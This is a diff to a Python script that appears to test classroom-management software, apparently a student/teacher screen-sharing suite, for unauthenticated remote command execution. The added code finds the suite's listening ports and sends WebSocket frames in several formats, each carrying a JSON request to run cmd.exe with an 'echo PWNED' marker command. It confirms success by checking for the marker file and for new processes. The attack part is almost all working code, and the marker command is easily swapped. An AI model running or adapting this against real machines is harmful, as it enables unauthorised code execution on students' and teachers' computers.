@@ -36,9 +36,11 @@ INTEREST = [5039, 5099, 9030, 9002, 9004, 8045, 9003, 9005]
 MARKER_NAMES = ["oe_inject_marker.txt"]
 
 OE_PROC_HINTS = (
-    "student", "teacher", "multiclient", "screenrender", "multirender",
-    "mmpc", "lisshelper", "scr", "sharedesktop", "audiorepeater",
-    "mediasender", "filetransfer", "client_console",
+    "student.exe", "studentlogic.dll", "teacher.exe", "multiclient.exe",
+    "screenrender.exe", "multirender.exe", "mmpc.exe", "lisshelper.exe",
+    "scrcapture.exe", "sharedesktop.exe", "audiorepeater.exe",
+    "mediasender.exe", "filetransferapp.exe", "client_console.exe",
+    "blackslient.exe", "screensender.exe", "screencapture.exe",
 )
 
 
@@ -210,6 +212,68 @@ def ws_send_binary(sock, payload):
     sock.sendall(bytes(header) + masked)
 
 
+def ws_send_text(sock, payload):
+    """Send one masked text frame (client -> server)."""
+    if isinstance(payload, str):
+        payload = payload.encode("utf-8")
+    header = bytearray([0x81])
+    n = len(payload)
+    mask = os.urandom(4)
+    if n < 126:
+        header.append(0x80 | n)
+    elif n < 65536:
+        header.append(0x80 | 126)
+        header += struct.pack(">H", n)
+    else:
+        header.append(0x80 | 127)
+        header += struct.pack(">Q", n)
+    header += mask
+    masked = bytes(b ^ mask[i % 4] for i, b in enumerate(payload))
+    sock.sendall(bytes(header) + masked)
+
+
+def ws_recv_some(sock, timeout=1.5):
+    """Collect whatever the server pushes (or nothing) within timeout."""
+    out = b""
+    try:
+        sock.settimeout(timeout)
+        while True:
+            try:
+                chunk = sock.recv(4096)
+            except socket.timeout:
+                break
+            if not chunk:
+                break
+            out += chunk
+            if len(out) > 65536:
+                break
+    except OSError:
+        pass
+    return out
+
+
+def snapshot_procs():
+    return process_map()
+
+
+def new_procs(before, after):
+    """Processes that appeared since `before` (pid -> name)."""
+    out = {}
+    for pid, name in after.items():
+        if pid not in before:
+            out[pid] = name
+    return out
+
+
+def build_body(cmd, f1, f2, json_text, a_seg=b"", with_len=False):
+    """[cmd][f1][f2][lenA][A][JSON]  optionally preceded by its u32 length."""
+    head = struct.pack("<IIII", cmd, f1, f2, len(a_seg))
+    payload = head + a_seg + json_text.encode("utf-8")
+    if with_len:
+        return struct.pack("<I", len(payload)) + payload
+    return payload
+
+
 def build_dispatcher_frame(cmd, f1, f2, json_text, a_seg=b""):
     """[u32 len][u32 cmd][u32 f1][u32 f2][u32 lenA][A][JSON]"""
     head = struct.pack("<IIII", cmd, f1, f2, len(a_seg))
@@ -258,13 +322,13 @@ def main():
         name = procs.get(row["pid"], "?")
         row = dict(row)
         row["proc"] = name
-        row["oe"] = any(h in name.lower() for h in OE_PROC_HINTS)
+        row["oe"] = name.lower() in OE_PROC_HINTS
         annotated.append(row)
 
     listeners = [r for r in annotated if r["state"] == "LISTENING"]
     oe_listeners = [r for r in listeners if r["oe"]]
     report["oe_processes"] = sorted(
-        {p: n for p, n in procs.items() if any(h in n.lower() for h in OE_PROC_HINTS)}.items()
+        {p: n for p, n in procs.items() if n.lower() in OE_PROC_HINTS}.items()
     )
     report["all_listener_count"] = len(listeners)
     report["oe_listeners"] = sorted(oe_listeners, key=lambda r: (r["proto"], r["port"]))
@@ -315,9 +379,12 @@ def main():
     inject_results = []
     if INJECT:
         lan = report["lan_ips"][0] if report["lan_ips"] else "127.0.0.1"
-        targets = [p for p, e in zip(tcp_ports, classifications)
-                   if e["loopback"]["ok"]]
+        targets = [e["port"] for e in classifications if e["loopback"]["ok"]]
         log("WS probe targets: %s" % targets)
+        para = 'echo PWNED> %TEMP%\\oe_inject_marker.txt'
+        payload_json = json.dumps(
+            {"Path": r"C:\Windows\System32\cmd.exe",
+             "Para": para, "Tag": 0}, separators=(",", ":"))
         for port in targets:
             for host_label, host in (("127.0.0.1", "127.0.0.1"), ("lan", lan)):
                 sock, resp, err = ws_handshake(host, port)
@@ -329,41 +396,62 @@ def main():
                 log("ws %s:%d -> %r %s" % (host, port, first, err))
                 if sock is None:
                     continue
+                hello = ws_recv_some(sock, 1.5)
+                ws_results[-1]["server_push_hex"] = hello[:512].hex()
+                ws_results[-1]["server_push_text"] = hello[:512].decode("latin-1", "replace")
+                log("    server push (%d bytes): %r" % (len(hello), hello[:120]))
                 if "101" not in first:
                     sock.close()
                     continue
 
-                para = 'echo PWNED> %TEMP%\\oe_inject_marker.txt'
-                payload_json = json.dumps(
-                    {"Path": r"C:\Windows\System32\cmd.exe",
-                     "Para": para, "Tag": 0}, separators=(",", ":"))
-                variants = [
-                    ("cmd0d f0 json_in_tail_A_empty", 0x0D, 0, 0, b"", False),
-                    ("cmd0d f0 json_in_A",            0x0D, 0, 0, payload_json.encode(), True),
-                    ("cmd0d f1 json_in_tail_A_empty", 0x0D, 1, 0, b"", False),
-                    ("cmd0d f0f0 raw_json_only",      0x0D, 0, 0, None, None),
+                # ---- frame variants ------------------------------------- #
+                # name, cmd, f1, f2, mode
+                #   mode: 'bin_nolen' | 'bin_len' | 'text_json' | 'text_nolen_hex'
+                plan = [
+                    ("bin_nolen cmd0d f0",      0x0D, 0, 0, "bin_nolen"),
+                    ("bin_nolen cmd0d f1",      0x0D, 1, 0, "bin_nolen"),
+                    ("bin_nolen cmd0d f0f1",    0x0D, 0, 1, "bin_nolen"),
+                    ("bin_len   cmd0d f0",      0x0D, 0, 0, "bin_len"),
+                    ("text_json cmd0d f0",      0x0D, 0, 0, "text_json"),
+                    ("text_json raw",           0x0D, 0, 0, "text_raw"),
+                    ("bin_nolen json_in_A",     0x0D, 0, 0, "bin_A"),
+                    ("bin_nolen bare_json",     0x0D, 0, 0, "bin_bare"),
                 ]
-                for label, cmd, f1, f2, a_seg, in_a in variants:
+                for label, cmd, f1, f2, mode in plan:
+                    before = snapshot_procs()
                     try:
-                        if a_seg is None:                       # bare JSON, no header
-                            frame = json.dumps(
-                                {"Path": r"C:\Windows\System32\cmd.exe",
-                                 "Para": para, "Tag": 0}).encode()
-                        else:
-                            tail = "" if in_a else payload_json
-                            frame = build_dispatcher_frame(cmd, f1, f2, tail, a_seg)
-                        ws_send_binary(sock, frame)
-                        time.sleep(1.2)
+                        if mode == "bin_nolen":
+                            frame = build_body(cmd, f1, f2, payload_json, b"", False)
+                            ws_send_binary(sock, frame)
+                        elif mode == "bin_len":
+                            frame = build_body(cmd, f1, f2, payload_json, b"", True)
+                            ws_send_binary(sock, frame)
+                        elif mode == "bin_A":
+                            frame = build_body(cmd, f1, f2, "", payload_json.encode(), False)
+                            ws_send_binary(sock, frame)
+                        elif mode == "bin_bare":
+                            frame = payload_json.encode()
+                            ws_send_binary(sock, frame)
+                        elif mode == "text_json":
+                            frame = payload_json.encode()
+                            ws_send_text(sock, frame)
+                        else:  # text_raw
+                            frame = payload_json.encode()
+                            ws_send_text(sock, frame)
+                        time.sleep(1.6)
                         marks = find_markers()
-                        inject_results.append({
+                        spawned = new_procs(before, snapshot_procs())
+                        rec = {
                             "port": port, "via": host_label, "variant": label,
                             "frame_len": len(frame),
                             "frame_hex_head": frame[:64].hex(),
                             "marker_found": bool(marks), "markers": marks,
-                        })
-                        log("inject %s:%d %-30s marker=%s"
-                            % (host, port, label, bool(marks)))
-                        if marks:
+                            "new_procs": spawned,
+                        }
+                        inject_results.append(rec)
+                        log("inject %s:%d %-22s marker=%-5s newprocs=%s"
+                            % (host, port, label, bool(marks), spawned))
+                        if marks or spawned:
                             break
                     except OSError as exc:
                         inject_results.append({
